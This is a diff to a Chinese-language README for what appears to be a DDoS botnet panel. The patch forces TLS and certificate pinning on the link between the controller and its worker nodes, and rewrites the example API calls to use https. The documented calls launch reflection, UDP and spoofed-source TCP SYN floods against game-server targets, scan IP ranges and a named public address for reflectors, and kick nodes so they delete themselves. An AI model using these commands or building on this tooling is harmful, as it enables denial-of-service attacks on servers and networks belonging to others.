@@ -76,14 +76,14 @@ Admin Token:  a1b2c3d4e5f6...  ← 用于登录仪表盘
 Worker Token: 7890abcdef12...  ← 分发给 Worker 节点使用
 ```
 
-浏览器打开 `http://<controller-ip>:8080`，使用 **Admin Token** 登录。
+浏览器打开 `https://<controller-host>:8080`，使用证书覆盖的域名或 IP，并用 **Admin Token** 登录。
 `/pool` — 反射器池管理（Steam 自动导入 + 手动添加）。
 
 ### 3. 启动 Worker
 
 ```bash
-# 最简启动（推荐）
-./worker -c <controller-ip>:9090 -token <worker-token>
+# 控制端使用受信任的 TLS 证书
+./worker -c <controller-domain>:9090 -token <worker-token>
 
 # 启用 L7 代理支持
 ./worker -c <controller-ip>:9090 -token <worker-token> -proxy
@@ -94,6 +94,19 @@ Worker Token: 7890abcdef12...  ← 分发给 Worker 节点使用
 # 安装为系统服务（开机自启）
 sudo ./worker -c <controller-ip>:9090 -token <worker-token> -install
 ```
+
+Controller 启动前要求工作目录下的 `data/cert/server.crt` 和 `data/cert/server.key`
+有效且匹配。请通过 HTTPS 打开面板。快速上线默认使用 Worker 的系统信任库，填写的域名
+须由证书覆盖，且所有 DNS 地址都须匹配控制端探测到的公网 IP。
+
+私有 CA 环境可将根 CA 加入各 Worker 主机的信任库，或传入 `-controller-ca /path/to/root-ca.pem`。
+续签叶证书时继续使用受信任的 CA。已配置 `-controller-cert-sha256` 的 Worker 应在续签前
+迁移到 CA 验证。在 Linux 上写好新证书和私钥后，向 Controller 发送 `SIGHUP` 触发热更新。
+校验失败时继续使用上一张证书。Worker 的 `-allow-plaintext` 仅用于连接旧版 Controller。
+
+> **blackout-lw 节点仍是明文 HTTP**。TLS-only 的 Controller 前面需要一段 TLS 终止
+> 才能接入 `/api/lw/*`（或等 lw 版本支持 TLS）。Go worker 自 v1.4.2 起支持证书校验，
+> Rust worker 尚不支持。
 
 **Worker 自动检测：**
 - 公网 IP 并生成节点 ID（如 `1-2-3-4-node1`）
@@ -108,6 +121,9 @@ sudo ./worker -c <controller-ip>:9090 -token <worker-token> -install
 - `-install` — 安装为 systemd/Windows 服务（可选）
 - `-daemon` — 免 nohup 后台运行（可选，适合非 root 小机器；日志 `data/worker.log`、PID `data/worker.pid`）
 - `-http-port` — Controller HTTP 端口（默认 8080；Controller 使用非默认 HTTP 端口时必须指定）
+- `-controller-ca` — 控制端 TLS 的 PEM CA 证书
+- `-controller-cert-sha256` — 固定控制端 TLS 证书 SHA-256 指纹（64 位十六进制）
+- `-allow-plaintext` — 无 TLS 控制端的显式明文选项（不能与 CA 或指纹并用）
 
 **默认行为：**
 - 带宽：无限制，Controller 断开时自动降级节流
@@ -355,7 +371,7 @@ CSP **不允许任何外部脚本源**：前端依赖已自托管（`web/static/
 
 ```bash
 # 创建组合攻击任务
-curl -X POST http://localhost:8080/api/tasks \
+curl -X POST https://localhost:8080/api/tasks \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"target":"1.2.3.4:27015","method":"combo","duration":60,
@@ -366,73 +382,73 @@ curl -X POST http://localhost:8080/api/tasks \
        ]}'
 
 # 创建单个攻击任务
-curl -X POST http://localhost:8080/api/tasks \
+curl -X POST https://localhost:8080/api/tasks \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"target":"1.2.3.4:27015","method":"vse","duration":60,"threads":20}'
 
 # 指定参与节点攻击（workers 为空 = 全部在线节点）
-curl -X POST http://localhost:8080/api/tasks \
+curl -X POST https://localhost:8080/api/tasks \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"target":"1.2.3.4:27015","method":"udp_stdhex","duration":60,"threads":20,
        "workers":["1-2-3-4-node1","5-6-7-8-node1"]}'
 
 # 踢出节点（停止攻击、自删除、防自动重启）
-curl -X POST http://localhost:8080/api/nodes/1-2-3-4-node1/kick \
+curl -X POST https://localhost:8080/api/nodes/1-2-3-4-node1/kick \
   -H "Authorization: Bearer <admin-token>"
 
 # 撤销踢出（在 worker 退出前）
-curl -X DELETE http://localhost:8080/api/nodes/1-2-3-4-node1/kick \
+curl -X DELETE https://localhost:8080/api/nodes/1-2-3-4-node1/kick \
   -H "Authorization: Bearer <admin-token>"
 
 # 检查更新（版本对比 + 说明 + 链接）
-curl http://localhost:8080/api/update/check \
+curl https://localhost:8080/api/update/check \
   -H "Authorization: Bearer <admin-token>"
 
 # 配置 GitHub Token（5000次/小时 + 版本列表）
-curl -X PUT http://localhost:8080/api/update/token \
+curl -X PUT https://localhost:8080/api/update/token \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"token":"ghp_..."}'
 
 # 整体升级（先 Workers 后 Controller）到指定版本
-curl -X POST "http://localhost:8080/api/update/all?version=v1.4.0" \
+curl -X POST "https://localhost:8080/api/update/all?version=v1.4.0" \
   -H "Authorization: Bearer <admin-token>"
 
 # 创建 TCP SYN 伪造源IP 攻击（仅 Linux）
-curl -X POST http://localhost:8080/api/tasks \
+curl -X POST https://localhost:8080/api/tasks \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"target":"1.2.3.4:27015","method":"tcp_syn_spoof","duration":60,"threads":200}'
 
 # 扫描单个 IP
-curl -X POST http://localhost:8080/api/scan \
+curl -X POST https://localhost:8080/api/scan \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"ip":"202.189.4.160","port":27015}'
 
 # 扫描 IP 段
-curl -X POST http://localhost:8080/api/scan \
+curl -X POST https://localhost:8080/api/scan \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '{"start_ip":"192.168.1.1","end_ip":"192.168.1.254","port":27015,"concurrency":50}'
 
 # 列出所有游戏池
-curl http://localhost:8080/api/pools -H "Authorization: Bearer <admin-token>"
+curl https://localhost:8080/api/pools -H "Authorization: Bearer <admin-token>"
 
 # 强制刷新某个游戏的 Steam 池
-curl -X POST http://localhost:8080/api/pools/ark/refresh \
+curl -X POST https://localhost:8080/api/pools/ark/refresh \
   -H "Authorization: Bearer <admin-token>"
 
 # 添加手动条目（自动扫描验证）
-curl -X POST http://localhost:8080/api/pools/other/add \
+curl -X POST https://localhost:8080/api/pools/other/add \
   -H "Authorization: Bearer <admin-token>" \
   -H "Content-Type: application/json" \
   -d '["1.2.3.4:27015","5.6.7.8:27016"]'
 
 # 检查反射器池版本（缓存用）
-curl http://localhost:8080/api/reflectors/version \
+curl https://localhost:8080/api/reflectors/version \
   -H "Authorization: Bearer <admin-token>"
 ```
 
@@ -467,7 +483,7 @@ ds/
 │   │   ├── self_update_windows.go # spawn 重启（Windows）
 │   │   ├── shodan.go         # Shodan API DNS 发现集成
 │   │   ├── spoof_probe.go    # UDP 欺骗探针监听 + 按 IP 伪造缓存
-│   │   └── tls.go            # 可选 TLS 证书加载 + 协议嗅探
+│   │   └── tls.go            # 强制 TLS 与证书热更新
 │   ├── worker/
 │   │   ├── worker.go         # gRPC 客户端 + 任务执行 + 自启动 + 踢出
 │   │   ├── update.go         # 云自更新（下载/校验/替换/重启）
